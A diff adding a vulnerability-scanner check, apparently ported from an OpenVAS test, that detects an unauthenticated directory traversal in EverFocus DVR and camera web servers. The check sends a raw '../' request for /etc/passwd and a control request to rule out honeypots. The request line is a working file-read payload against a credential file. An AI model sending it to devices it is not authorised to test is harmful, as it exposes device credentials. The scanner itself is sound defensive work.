@@ -1,0 +1,129 @@
+# EverFocus devices (EPARA / EPHD / ECOR series) — directory traversal in the web server
+#
+# The embedded web server of several EverFocus DVRs and cameras resolves "../" in the request path,
+# so any file of the device (including /etc/passwd) can be read without a login. No CVE is assigned.
+# The devices announce themselves with an authentication realm starting with EPARA, EPHD or ECOR.
+#
+# Detection (QoD 75): the landing page must challenge with a Basic/Digest realm named EPARA..., EPHD...
+# or ECOR..., then GET /../../../../../../../../../../../../../../../etc/passwd (sent verbatim over
+# tcp_connect so the dots survive) must return a root account line root:<x>:0:0: . A control request
+# for a random non-existent file through the same traversal must NOT return one (a service that answers
+# every request with a password file is a honeypot, not this bug).
+#
+# The verdict is computed in a script so the account line (it can hold a password hash) is never copied
+# into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2013/gb_everfocus_multiple_devices_lfi_03_2013.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control (honeypot rejection) and an exact account-line
+# pattern instead of a loose file-content match.
+uid: 3dd1b8ab-20ee-4ad1-91ae-f99e9ff0dd1c
+name: "EverFocus device web server directory traversal"
+description: |
+  Detects the unauthenticated directory traversal in the embedded web server of EverFocus DVRs and
+  cameras (authentication realm EPARA, EPHD or ECOR).
+
+  The test first checks that the landing page challenges with such a realm, then requests a traversal
+  to /etc/passwd, sent verbatim over a raw connection, and reports the finding when the reply holds a
+  root account line of that file. A control request that asks for a random non-existent file through
+  the same traversal must not return such a line, which rules out services that answer everything with
+  a password file. The device's files are only read.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [everfocus, dvr, camera, embedded, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://www.everfocus.com/"
+
+steps:
+  - id: init-landing
+    action: set_var
+    var_name: landing
+    var_value: {status: 0, headers: {}}
+
+  - id: landing
+    action: http_request
+    method: GET
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: landing
+
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {ok: false}
+
+  - id: gate-check
+    action: script
+    store_as: gate
+    condition: "landing.status > 0"
+    code: |
+      let h = if type_of(landing.headers["www-authenticate"]) == "string" { landing.headers["www-authenticate"] } else { "" };
+      #{ ok: ereg("realm=\"(EPARA|EPHD|ECOR)[^\"]+\"", h) }
+
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis-" + rand_hex(6) + ".conf" }
+    store_as: q
+
+  - id: init-lfi
+    action: set_var
+    var_name: lfi
+    var_value: {connected: false, banner: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: lfi
+    action: tcp_connect
+    port: "{{port}}"
+    condition: "gate.ok"
+    send: "GET /../../../../../../../../../../../../../../../etc/passwd HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: lfi
+
+  - id: ctl
+    action: tcp_connect
+    port: "{{port}}"
+    condition: 'lfi.connected == true && type_of(lfi.banner) == "string" && ereg("root:[^:\\r\\n]*:0:0:", lfi.banner)'
+    send: "GET /../../../../../../../../../../../../../../../etc/{{q.ctl}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  # The verdict is computed here so the account line (it can hold a password hash) is never copied into
+  # the finding: the match below reads a plain boolean.
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'lfi.connected == true && ctl.connected == true && type_of(lfi.banner) == "string" && type_of(ctl.banner) == "string"'
+    code: |
+      #{ ok: ereg("root:[^:\\r\\n]*:0:0:", lfi.banner) && !ereg("root:[^:\\r\\n]*:0:0:", ctl.banner) }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "EverFocus device web server directory traversal"
+        description: "The web server of this EverFocus device returned a root account line for a traversal to /etc/passwd, while the same traversal to a random file name returned none: any file of the device, including its stored credentials, can be read without a login."
+        remediation: "Install a firmware update from the vendor if one exists, otherwise restrict access to the device web interface to a trusted network; change the device passwords after exposure."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /<15 x ../>etc/passwd on port {{port}} returned a root account line; a random file name did not"
+      stop: true
